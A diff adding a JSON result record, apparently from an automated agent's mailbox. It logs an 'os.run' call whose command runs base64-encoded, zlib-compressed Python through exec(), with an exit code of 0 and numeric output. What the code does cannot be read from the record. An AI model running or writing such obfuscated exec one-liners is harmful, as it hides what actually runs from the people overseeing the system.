@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-ig-df4-static-001",
+  "replyTo": "task-20261129-ig-df4-static-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T07:12:00.963860+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNpdjc1OwzAQhO95itxsFydpqgqJIJ/4OQDhAIVLFFVuYlerNra1tovy9jhcKnHZnVntfAOTsxhyHw8O7aC8z5wgD031Aib6olUjyAqMD/KIcto/6u3z2b+3r99YTm5LsllckyVGQzui9eTUkXBSXNJQiBYXA4S75aaT0c6LDfeDPCtxt27q2zXXFicZRGqZl+/lC+XPBUZlk3TgVFOTng/ShYhqb2NwMYgdRsVKH8bkM40JtkqweyPOytCZVZXGrBXd3MFKY0PhpmZJ9HlqyyEHk6M0R0UN67NRdGijGamPE5UHT9sO+u7UF2kX9aLYX+x0jWlkLDXwDfsPrPmCdAgmUPLx9Pn1tiPc8JFlvxIadyE=')).decode())\nRESULT 7 [0.04, 0.3, 0.22, 0.24, 0.29, 0.01]\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-104200.log",
+    "duration_ms": 2196,
+    "success": true
+  }
+}
